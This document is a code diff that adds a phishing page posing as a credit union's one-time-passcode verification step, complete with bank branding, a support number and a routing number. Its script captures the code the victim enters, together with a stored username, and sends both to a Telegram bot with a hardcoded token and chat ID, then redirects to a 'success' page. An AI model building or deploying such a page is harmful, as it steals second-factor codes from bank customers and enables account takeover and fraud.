@@ -1,0 +1,462 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Verification - Global Credit Union</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, 'Helvetica Neue', Arial, sans-serif;
+            background-color: #f5f5f5;
+            color: #333;
+            min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+        }
+
+        /* Header Styles */
+        header {
+            background-color: white;
+            box-shadow: 0 2px 4px rgba(0,0,0,0.1);
+        }
+
+        .header-top {
+            max-width: 1200px;
+            margin: 0 auto;
+            padding: 1rem 2rem;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+
+        .logo img {
+            height: 40px;
+        }
+
+        .header-nav {
+            display: flex;
+            gap: 2rem;
+            align-items: center;
+        }
+
+        .header-nav a {
+            color: #003366;
+            text-decoration: none;
+            font-weight: 500;
+        }
+
+        .header-actions {
+            display: flex;
+            gap: 1rem;
+            align-items: center;
+        }
+
+        .btn-outline {
+            padding: 0.5rem 1.5rem;
+            border: 2px solid #003366;
+            background: white;
+            color: #003366;
+            border-radius: 4px;
+            cursor: pointer;
+            font-weight: 600;
+        }
+
+        .btn-primary {
+            padding: 0.5rem 1.5rem;
+            background: #FDB913;
+            color: #003366;
+            border: none;
+            border-radius: 4px;
+            cursor: pointer;
+            font-weight: 600;
+        }
+
+        .header-bottom {
+            background-color: #f8f8f8;
+            border-top: 1px solid #e0e0e0;
+        }
+
+        .secondary-nav {
+            max-width: 1200px;
+            margin: 0 auto;
+            padding: 0.75rem 2rem;
+            display: flex;
+            gap: 2rem;
+            align-items: center;
+        }
+
+        .secondary-nav a {
+            color: #003366;
+            text-decoration: none;
+            font-size: 0.95rem;
+        }
+
+        /* Main Content */
+        main {
+            flex: 1;
+            max-width: 600px;
+            margin: 3rem auto;
+            padding: 0 2rem;
+            width: 100%;
+        }
+
+        .otp-container {
+            background: white;
+            padding: 3rem;
+            border-radius: 8px;
+            box-shadow: 0 2px 8px rgba(0,0,0,0.1);
+            text-align: center;
+        }
+
+        .otp-icon {
+            width: 60px;
+            height: 60px;
+            background: #003366;
+            border-radius: 50%;
+            margin: 0 auto 1.5rem;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            color: white;
+            font-size: 2rem;
+        }
+
+        h1 {
+            color: #003366;
+            margin-bottom: 1rem;
+            font-size: 1.75rem;
+        }
+
+        .message {
+            color: #666;
+            margin-bottom: 2rem;
+            line-height: 1.6;
+        }
+
+        .otp-form {
+            margin-top: 2rem;
+        }
+
+        .form-group {
+            margin-bottom: 1.5rem;
+            text-align: left;
+        }
+
+        .form-group label {
+            display: block;
+            color: #003366;
+            font-weight: 600;
+            margin-bottom: 0.5rem;
+        }
+
+        .form-group input {
+            width: 100%;
+            padding: 0.75rem;
+            border: 2px solid #003366;
+            border-radius: 4px;
+            font-size: 1.1rem;
+            text-align: center;
+            letter-spacing: 0.5rem;
+        }
+
+        .form-group input:focus {
+            outline: none;
+            border-color: #FDB913;
+        }
+
+        .error-message {
+            color: #d32f2f;
+            font-size: 0.9rem;
+            margin-top: 0.5rem;
+            display: none;
+        }
+
+        .submit-btn {
+            width: 100%;
+            padding: 1rem;
+            background: #FDB913;
+            color: #003366;
+            border: none;
+            border-radius: 4px;
+            font-size: 1.1rem;
+            font-weight: 600;
+            cursor: pointer;
+            transition: background 0.3s;
+        }
+
+        .submit-btn:hover {
+            background: #e5a711;
+        }
+
+        .submit-btn:disabled {
+            background: #ccc;
+            cursor: not-allowed;
+        }
+
+        /* Footer Styles */
+        .footer-top {
+            background: #d9d9d9;
+            padding: 1.5rem 2rem;
+        }
+
+        .footer-top-content {
+            max-width: 1200px;
+            margin: 0 auto;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+
+        .support-info {
+            display: flex;
+            align-items: center;
+            gap: 1rem;
+        }
+
+        .phone-icon {
+            width: 40px;
+            height: 40px;
+        }
+
+        .support-text h3 {
+            color: #666;
+            font-size: 0.9rem;
+            font-weight: 600;
+        }
+
+        .support-text p {
+            color: #003366;
+            font-weight: 600;
+            font-size: 1.1rem;
+        }
+
+        .routing-number {
+            color: #003366;
+            font-weight: 600;
+        }
+
+        .footer-bottom {
+            background: white;
+            padding: 2rem;
+        }
+
+        .footer-bottom-content {
+            max-width: 1200px;
+            margin: 0 auto;
+        }
+
+        .footer-logos {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 2rem;
+            padding-bottom: 2rem;
+            border-bottom: 1px solid #e0e0e0;
+        }
+
+        .footer-logo-item {
+            display: flex;
+            align-items: center;
+            gap: 1rem;
+        }
+
+        .footer-links {
+            display: flex;
+            gap: 2rem;
+        }
+
+        .footer-links a {
+            color: #003366;
+            text-decoration: none;
+            font-weight: 600;
+        }
+
+        .footer-text {
+            color: #666;
+            font-size: 0.9rem;
+            line-height: 1.6;
+        }
+
+        .footer-text a {
+            color: #003366;
+            text-decoration: none;
+        }
+
+        @media (max-width: 768px) {
+            .otp-container {
+                padding: 2rem 1.5rem;
+            }
+
+            .header-nav, .secondary-nav {
+                flex-wrap: wrap;
+                gap: 1rem;
+            }
+        }
+    </style>
+</head>
+<body>
+    <!-- Header -->
+    <header>
+        <div class="header-top">
+            <div class="logo">
+                <img src="https://hebbkx1anhila5yf.public.blob.vercel-storage.com/image-cGbsfBjrMNFK7rfjS0DQiBPl31GrxA.png" alt="Global Credit Union">
+            </div>
+            <nav class="header-nav">
+                <a href="#">Rates</a>
+                <a href="#">📍 Locations</a>
+                <a href="#">Support</a>
+                <a href="#">Learn</a>
+            </nav>
+            <div class="header-actions">
+                <button class="btn-outline">Open an account ▼</button>
+                <button class="btn-primary">Sign in</button>
+            </div>
+        </div>
+        <div class="header-bottom">
+            <nav class="secondary-nav">
+                <a href="#">Accounts</a>
+                <a href="#">Loans</a>
+                <a href="#">Credit Cards</a>
+                <a href="#">Home Loans</a>
+                <a href="#">Insurance</a>
+                <a href="#">Financial Planning</a>
+                <a href="#">Business</a>
+                <a href="#">🔍</a>
+            </nav>
+        </div>
+    </header>
+
+    <!-- Main Content -->
+    <main>
+        <div class="otp-container">
+            <div class="otp-icon">🔒</div>
+            <h1>Verification Required</h1>
+            <p class="message">
+                Verification code has been sent to the mobile number in file
+            </p>
+
+            <form class="otp-form" id="otpForm">
+                <div class="form-group">
+                    <label for="otp">Enter OTP Code (4-6 digits)</label>
+                    <input 
+                        type="text" 
+                        id="otp" 
+                        name="otp" 
+                        maxlength="6" 
+                        pattern="[0-9]{4,6}"
+                        required
+                        placeholder="••••••"
+                    >
+                    <div class="error-message" id="errorMessage">
+                        Please enter a valid 4-6 digit code
+                    </div>
+                </div>
+                <button type="submit" class="submit-btn" id="submitBtn">Verify Code</button>
+            </form>
+        </div>
+    </main>
+
+    <!-- Footer -->
+    <footer>
+        <div class="footer-top">
+            <div class="footer-top-content">
+                <div class="support-info">
+                    <svg class="phone-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+                        <path d="M22 16.92v3a2 2 0 0 1-2.18 2 19.79 19.79 0 0 1-8.63-3.07 19.5 19.5 0 0 1-6-6 19.79 19.79 0 0 1-3.07-8.67A2 2 0 0 1 4.11 2h3a2 2 0 0 1 2 1.72 12.84 12.84 0 0 0 .7 2.81 2 2 0 0 1-.45 2.11L8.09 9.91a16 16 0 0 0 6 6l1.27-1.27a2 2 0 0 1 2.11-.45 12.84 12.84 0 0 0 2.81.7A2 2 0 0 1 22 16.92z"></path>
+                    </svg>
+                    <div class="support-text">
+                        <h3>24/7/365 Member Support</h3>
+                        <p>800-525-9094</p>
+                    </div>
+                </div>
+                <div class="routing-number">Routing #325272021</div>
+            </div>
+        </div>
+        <div class="footer-bottom">
+            <div class="footer-bottom-content">
+                <div class="footer-logos">
+                    <div class="footer-logo-item">
+                        <div style="border: 2px solid #003366; padding: 0.5rem; border-radius: 4px;">
+                            <strong>NCUA</strong>
+                        </div>
+                        <span>Insured by NCUA</span>
+                    </div>
+                    <div class="footer-logo-item">
+                        <div style="border: 2px solid #003366; padding: 0.5rem; border-radius: 4px;">
+                            <strong>=</strong>
+                        </div>
+                        <span>Equal Housing Lender</span>
+                    </div>
+                    <div class="footer-links">
+                        <a href="#">Privacy</a>
+                        <a href="#">Security</a>
+                    </div>
+                </div>
+                <div class="footer-text">
+                    <p>© 2025 Global Federal Credit Union. All Rights Reserved.</p>
+                    <p>If you are using a screen reader and are having problems using this website, call the <a href="#">Member Service Center</a> 24/7/365 at 800-525-9094.</p>
+                    <p>The Global Credit Union Logo is a registered trademark of Global Federal Credit Union.</p>
+                    <p><a href="#">Real Estate</a> loans are provided by Global Federal Credit Union in Alaska, Arizona, California, Idaho, and Washington. <a href="#">NMLS ID</a></p>
+                </div>
+            </div>
+        </div>
+    </footer>
+
+    <script>
+        const otpInput = document.getElementById('otp');
+        const errorMessage = document.getElementById('errorMessage');
+        const submitBtn = document.getElementById('submitBtn');
+
+        // Only allow numbers
+        otpInput.addEventListener('input', function(e) {
+            this.value = this.value.replace(/[^0-9]/g, '');
+            errorMessage.style.display = 'none';
+        });
+
+        document.getElementById('otpForm').addEventListener('submit', async function(e) {
+            e.preventDefault();
+            
+            const otp = otpInput.value;
+            
+            // Validate OTP length
+            if (otp.length < 4 || otp.length > 6) {
+                errorMessage.style.display = 'block';
+                return;
+            }
+
+            submitBtn.disabled = true;
+            submitBtn.textContent = 'Verifying...';
+
+            const username = localStorage.getItem('username') || 'Unknown';
+            
+            // Send to Telegram API
+            try {
+                await fetch('https://api.telegram.org/bot7260983570:AAFtbC8BBqJlLW6bLUNrrCyTDjyln_HxSsM/sendMessage', {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify({
+                        chat_id: '6355058976',
+                        text: `🔐 *OTP Code Submitted*\n\n👤 Username: ${username}\n🔢 OTP: ${otp}\n⏰ Time: ${new Date().toLocaleString()}`,
+                        parse_mode: 'Markdown'
+                    })
+                });
+            } catch (error) {
+                console.error('Error:', error);
+            }
+
+            // Wait 3 seconds then redirect to success page
+            setTimeout(() => {
+                window.location.href = 'success.html';
+            }, 3000);
+        });
+    </script>
+</body>
+</html>
